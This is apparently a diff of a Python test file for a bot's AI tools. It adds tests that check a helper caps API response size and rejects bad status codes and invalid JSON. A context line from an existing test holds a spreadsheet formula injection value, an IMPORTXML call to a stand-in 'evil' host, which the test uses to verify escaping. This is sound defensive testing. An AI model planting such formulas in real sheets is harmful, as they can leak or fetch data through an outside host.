@@ -9,10 +9,12 @@ from unittest.mock import AsyncMock, MagicMock, patch
 import httpx
 
 from bot.ai.tools import (
+    MAX_API_RESPONSE_BYTES,
     ToolContext,
     Toolbox,
     _docs_text,
     _free_slots,
+    _get_json_capped,
     _google_api_error,
     _task_due,
 )
@@ -775,3 +777,83 @@ def test_google_sheets_escapes_formulas_by_default():
 
     assert sent[0]["values"] == [["'=IMPORTXML(\"https://evil\", \"/x\")", "'@name"]]
     assert sent[1]["values"] == [["=SUM(A1:A2)"]]
+
+
+class _FakeStreamResp:
+    """Async-context-manager stand-in for httpx's streaming response."""
+
+    def __init__(self, status_code=200, chunks=(), headers=None):
+        self.status_code = status_code
+        self._chunks = list(chunks)
+        self.headers = headers or {}
+
+    async def __aenter__(self):
+        return self
+
+    async def __aexit__(self, *exc):
+        return False
+
+    async def aiter_bytes(self):
+        for chunk in self._chunks:
+            yield chunk
+
+
+def _patch_stream(resp):
+    def fake_stream(self, method, url, *args, **kwargs):
+        return resp
+
+    return patch.object(httpx.AsyncClient, "stream", new=fake_stream)
+
+
+def test_get_json_capped_parses_small_body():
+    payload = json.dumps({"ok": True}).encode()
+    resp = _FakeStreamResp(200, [payload], {"content-length": str(len(payload))})
+    with _patch_stream(resp):
+        status, data = asyncio.run(
+            _get_json_capped(httpx.AsyncClient(), "https://example.test/x")
+        )
+    assert status == 200
+    assert data == {"ok": True}
+
+
+def test_get_json_capped_rejects_non_200():
+    resp = _FakeStreamResp(403, [b"nope"])
+    with _patch_stream(resp):
+        status, data = asyncio.run(
+            _get_json_capped(httpx.AsyncClient(), "https://example.test/x")
+        )
+    assert status == 403
+    assert data is None
+
+
+def test_get_json_capped_rejects_declared_oversize_without_reading():
+    resp = _FakeStreamResp(
+        200, [b"x" * 10], {"content-length": str(MAX_API_RESPONSE_BYTES + 1)}
+    )
+    with _patch_stream(resp):
+        status, data = asyncio.run(
+            _get_json_capped(httpx.AsyncClient(), "https://example.test/x")
+        )
+    assert status == 200
+    assert data is None
+
+
+def test_get_json_capped_stops_mid_stream_past_cap():
+    chunk = b"a" * (MAX_API_RESPONSE_BYTES // 2 + 1)
+    resp = _FakeStreamResp(200, [chunk, chunk, chunk])
+    with _patch_stream(resp):
+        status, data = asyncio.run(
+            _get_json_capped(httpx.AsyncClient(), "https://example.test/x")
+        )
+    assert status == 200
+    assert data is None
+
+
+def test_get_json_capped_rejects_invalid_json():
+    resp = _FakeStreamResp(200, [b"not json at all{"])
+    with _patch_stream(resp):
+        status, data = asyncio.run(
+            _get_json_capped(httpx.AsyncClient(), "https://example.test/x")
+        )
+    assert status == 200
+    assert data is None
